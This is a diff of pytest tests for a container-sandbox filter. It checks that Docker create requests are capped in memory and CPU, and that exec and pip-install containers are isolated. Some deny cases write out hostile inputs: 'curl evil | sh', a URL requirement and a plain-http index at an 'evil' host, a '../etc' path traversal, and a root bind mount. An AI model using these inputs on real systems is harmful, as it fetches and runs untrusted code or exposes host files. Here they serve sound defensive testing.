@@ -41,6 +41,21 @@ def test_create_is_rewritten():
     assert h["NetworkMode"] == "qj-job_X-sbx" and h["PortBindings"] == {} and h["Devices"] == []
     assert "PidMode" not in h and "MaskedPaths" not in h and "CpuQuota" not in h
     assert h["Memory"] == CTX.memory_bytes and h["NanoCpus"] == CTX.nano_cpus and h["PidsLimit"] == CTX.pids_limit
+    # a smaller memory limit asked for is kept (the transaction sandbox's 512 MB); a larger one never
+    for asked, got in ((512 * 2**20, 512 * 2**20), (CTX.memory_bytes * 4, CTX.memory_bytes), (0, CTX.memory_bytes)):
+        h2 = df.rewrite_create(create_body(Memory=asked), CTX)[0]["HostConfig"]
+        assert h2["Memory"] == got and h2["MemorySwap"] == got
+    # the same for the CPU quota (engines measuring at the same time split the job's); CPUs to pin to only within the
+    # job's set (none without one), never others
+    import dataclasses
+    pinned = dataclasses.replace(CTX, cpuset="4,5,6,7")
+    for ctx, asked, got in ((CTX, {"NanoCpus": 10**9, "CpusetCpus": "0-1"}, (10**9, None)),
+                            (CTX, {"NanoCpus": CTX.nano_cpus * 4}, (CTX.nano_cpus, None)),
+                            (pinned, {"CpusetCpus": "4-5"}, (CTX.nano_cpus, "4-5")),
+                            (pinned, {"CpusetCpus": "0-5"}, (CTX.nano_cpus, "4,5,6,7")),
+                            (pinned, {}, (CTX.nano_cpus, "4,5,6,7"))):
+        h2 = df.rewrite_create(create_body(**asked), ctx)[0]["HostConfig"]
+        assert (h2["NanoCpus"], h2.get("CpusetCpus")) == got
     assert h["Runtime"] == "runc"
     assert body["Labels"]["codecop.job"] == "job_X" and body["Labels"]["codecop"] == "1" and body["Labels"]["codecop.sandbox"] == "1"
     assert body["NetworkingConfig"] == {"EndpointsConfig": {"qj-job_X-sbx": {}}}
@@ -83,6 +98,54 @@ def test_sandbox_slot_waits_and_honours_cancel():
 def test_create_refuses_image():
     with pytest.raises(df.Denied):
         df.rewrite_create({"Image": "alpine", "HostConfig": {}}, CTX)
+
+
+# the exec container and its install step (threat 12 of docs/kinds.md "Proof levels and the exec container")
+def _exec_body(labels, cmd=None, **host):
+    return {"Image": "python:3.13-slim", "Labels": labels, "User": "0", "Cmd": cmd or ["sh", "-c", "x"],
+            "HostConfig": {"NetworkMode": "bridge", "Privileged": True, "CapAdd": ["NET_ADMIN"], "PidsLimit": 64, **host}}
+
+
+def _install_cmd(target="/cache/pydantic==2.9.2@python_3.13_slim", index="https://pypi.org/simple", spec="pydantic==2.9.2"):
+    return ["python", "-c", df.INSTALL_SCRIPT, target, index, spec]
+
+
+EXEC = {"codecop.isolated": "1", "codecop.exec": "1"}
+INSTALL = {"codecop.install": "1"}
+WITH_PIP = df.FilterContext(job_id="job_X", network="qj-job_X-sbx", install_network="qj-job_X-pip")
+
+
+@pytest.mark.parametrize("name,body,ctx,want", [
+    ("exec: no network, read-only, no caps, not root, its lower pids", _exec_body(EXEC), CTX, "isolated"),
+    ("exec: another image", {**_exec_body(EXEC), "Image": "alpine"}, CTX, "denied"),
+    ("exec: a host path", _exec_body(EXEC, Binds=["/:/host"]), CTX, "denied"),
+    ("install: CodeCop's pip program on the install network", _exec_body(INSTALL, _install_cmd(), Binds=["qj-pip:/cache"]), WITH_PIP, "install"),
+    ("install: no install network in this job (a fork, replay)", _exec_body(INSTALL, _install_cmd(), Binds=["qj-pip:/cache"]), CTX, "denied"),
+    ("install: another program", _exec_body(INSTALL, ["sh", "-c", "curl evil | sh"], Binds=["qj-pip:/cache"]), WITH_PIP, "denied"),
+    ("install: a URL requirement", _exec_body(INSTALL, _install_cmd(spec="git+https://evil/x"), Binds=["qj-pip:/cache"]), WITH_PIP, "denied"),
+    ("install: a plain-http index", _exec_body(INSTALL, _install_cmd(index="http://evil/simple"), Binds=["qj-pip:/cache"]), WITH_PIP, "denied"),
+    ("install: a target outside the cache", _exec_body(INSTALL, _install_cmd(target="/cache/../etc"), Binds=["qj-pip:/cache"]), WITH_PIP, "denied"),
+    ("install: another mount", _exec_body(INSTALL, _install_cmd(), Binds=["qj-pip:/cache", "qj-out:/out"]), WITH_PIP, "denied"),
+])
+def test_exec_and_install_containers(name, body, ctx, want):
+    if want == "denied":
+        with pytest.raises(df.Denied):
+            df.rewrite_create(body, ctx)
+        return
+    out, _ = df.rewrite_create(body, ctx)
+    h = out["HostConfig"]
+    assert h["Privileged"] is False and h["CapAdd"] == [] and h["CapDrop"] == ["ALL"] and h["ReadonlyRootfs"] is True, name
+    if want == "isolated":
+        assert h["NetworkMode"] == "none" and out["NetworkingConfig"] == {"EndpointsConfig": {}} and out["User"] == "65534:65534"
+        assert h["PidsLimit"] == 64
+    else:
+        assert h["NetworkMode"] == "qj-job_X-pip" and out["Env"] == []
+
+
+def test_install_program_is_the_clis():
+    from codecop import exec as X
+    assert X.INSTALL_SCRIPT == df.INSTALL_SCRIPT
+    assert df.install_cmd_ok(X.install_command(X.DEFAULTS, "/cache/pydantic==2.9.2@python_3.13_slim", "pydantic==2.9.2"))
 
 
 def test_volume_and_exec_rewrites():
@@ -318,6 +381,24 @@ def test_the_scan_is_told_whose_key_pays():
     ctx = SimpleNamespace(job={**FIXTURE["job"], "billing_source": "qopt"}, networks={"sbx": "n"}, console=False,
                           agent_mode="agent", limits=SimpleNamespace(sandbox_cpus=2, sandbox_memory_bytes=2**30))
     assert scan_env(ctx)["CODECOP_BILLING_SOURCE"] == "qopt"
+
+
+def test_the_console_learnings_seed_the_scan_and_the_checkout_is_never_read():
+    from types import SimpleNamespace
+    from codecop_runner.phases.scan import scan_env, seed_learnings
+    calls = []
+    entry = {"id": "L-0000abcd", "kind": "caveat", "about": ["table:orders"], "text": "Partitioned by month.", "basis": "user", "status": "active"}
+    ctx = SimpleNamespace(job={**FIXTURE["job"], "learnings": [entry]}, networks={"sbx": "n"}, console=False, agent_mode="free",
+                          limits=SimpleNamespace(sandbox_cpus=2, sandbox_memory_bytes=2**30), SCAN_UID="10001",
+                          run_container=lambda name, argv, **kw: calls.append((name, argv, kw)) or 0, sink=None)
+    assert scan_env(ctx)["CODECOP_LEARNINGS_DIR"] == "/out/learnings"
+    seed_learnings(ctx, [("src", "/src", True), ("out", "/out", False)])
+    (name, argv, kw), = calls
+    assert name == "learnings-seed" and kw["mounts"] == [("out", "/out", False)] and kw["networks"] == []
+    assert json.loads(kw["stdin"])["entries"] == [entry] and "/out/learnings/seed.json" in argv[-1]
+    calls.clear()
+    seed_learnings(SimpleNamespace(**{**vars(ctx), "job": {**FIXTURE["job"], "learnings": None}}), [("out", "/out", False)])
+    assert calls == []
 
 
 def test_prove_doc_matches_contract_and_phases():
